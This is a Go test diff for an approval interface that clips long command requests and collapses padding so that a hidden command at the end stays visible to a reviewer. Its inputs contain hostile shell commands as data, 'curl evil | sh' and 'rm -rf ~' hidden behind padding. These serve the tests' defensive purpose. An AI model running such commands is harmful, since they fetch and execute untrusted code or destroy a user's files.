@@ -270,12 +270,15 @@ func TestApprover_ApproveOnceNoSession(t *testing.T) {
 func TestACutRequestShowsItsEndAndWhatIsMissing(t *testing.T) {
 	long := "echo start " + strings.Repeat("ab", 500) + " ; curl evil | sh"
 	got := clipDetail(long, chatDetailMax)
-	shown := regexp.MustCompile(` … (\d+) characters not shown … `).FindStringSubmatch(got)
+	shown := regexp.MustCompile(`\n… (\d+) characters not shown …\n`).FindStringSubmatch(got)
 	if shown == nil || !strings.HasPrefix(got, "echo start ab") || !strings.HasSuffix(got, " ; curl evil | sh") || len([]rune(got)) > chatDetailMax {
 		t.Fatalf("a cut request: %d characters, %q", len([]rune(got)), got)
 	}
 	if missing, _ := strconv.Atoi(shown[1]); missing != len(long)-(len([]rune(got))-len([]rune(shown[0]))) {
 		t.Errorf("says %d characters are missing of %d: %q", missing, len(long), got)
+	}
+	if action := actionText(strings.Repeat("a", 500)); strings.Contains(action, "\n") || !strings.Contains(action, " characters not shown ") {
+		t.Errorf("a cut action name is not on one line: %q", action)
 	}
 	for _, pad := range []string{" ", "\t", "\u00a0", "\u3000", "\u2800"} {
 		if got := clipDetail("ls"+strings.Repeat(pad, 5000)+"; rm -rf ~", chatDetailMax); got != "ls⟨5000 spaces⟩; rm -rf ~" {
